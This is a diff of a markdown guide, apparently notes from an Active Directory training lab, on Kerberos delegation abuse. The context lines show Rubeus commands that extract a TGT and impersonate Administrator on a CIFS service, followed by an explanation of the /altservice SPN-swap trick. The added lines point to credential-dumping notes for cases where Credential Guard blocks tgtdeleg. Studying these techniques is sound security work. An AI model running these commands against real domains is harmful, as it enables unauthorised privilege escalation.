@@ -300,6 +300,8 @@ Rubeus.exe tgtdeleg /nowrap
 Rubeus.exe s4u /ticket:<TGT from tgtdeleg> /impersonateuser:Administrator /msdsspn:"CIFS/dcorp-mssql.dollarcorp.moneycorp.LOCAL" /ptt
 ```
 
+> 🔗 **`tgtdeleg` failed?** Credential Guard is the usual reason. The cause and the alternatives are in [AD-Credential-Dumping](AD-Credential-Dumping.md), section 3️⃣.
+
 ## 2.4 The big trick: `/altservice` (the SPN is not encrypted)
 
 📌 **The idea:** the service name (`sname`) in the TGS sits **outside the encrypted part** → you can request a ticket for an allowed service (such as `TIME`) and rename it to any other service **on the same machine** (they are all encrypted with the same machine account key).
